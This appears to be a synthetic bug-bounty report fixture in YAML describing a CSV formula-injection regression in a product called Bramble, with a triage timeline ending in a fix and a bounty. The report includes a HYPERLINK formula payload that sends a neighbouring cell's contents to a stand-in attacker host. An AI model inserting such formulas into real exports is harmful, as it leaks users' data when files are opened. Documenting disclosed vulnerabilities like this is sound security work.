@@ -1,0 +1,65 @@
+id: BRM-156
+title: "Formula injection in the CSV data export (regression after the latest release)"
+vulnerability_information: |
+  Hello Bramble security,
+
+  Formula injection in the CSV data export (regression after the latest release).
+
+  **Request**
+  ```
+  Set the account name to `=HYPERLINK("https://attacker.example?x="&A1,"x")`, export, open in a spreadsheet.
+  ```
+
+  **Result**
+  The cell is evaluated as a formula.
+
+  **Impact**
+  Exported data can exfiltrate neighbouring cells when opened.
+
+  I checked hacktivity and didn't see this one disclosed, so hopefully it's new.
+impact: |
+  Exported data can exfiltrate neighbouring cells when opened.
+timeline:
+  - after: 45m
+    by: team
+    do: comment
+    message: "Thanks for the report, we're reproducing it."
+  - after: 30m
+    by: team
+    do: comment
+    internal: true
+    message: "Repro'd. CWE-1236. Rating low."
+  - after: 20m
+    by: team
+    do: state
+    state: triaged
+    message: "Reproduced — triaged."
+  - after: 10m
+    by: team
+    do: severity
+    rating: low
+  - after: 15m
+    by: team
+    do: comment
+    message: "We've rated this low rather than medium: it needs user interaction."
+  - after: 3h
+    by: reporter
+    do: comment
+    message: "Understood, thanks for explaining the rating."
+  - after: 4d
+    by: reporter
+    do: comment
+    message: "Any update on this one?"
+  - after: 5h
+    by: team
+    do: comment
+    message: "Fix is in review, should ship this week."
+  - after: 7d
+    by: team
+    do: state
+    state: resolved
+    message: Export prefixes formula-leading cells with a quote.
+  - after: 1d
+    by: team
+    do: bounty
+    amount: 150
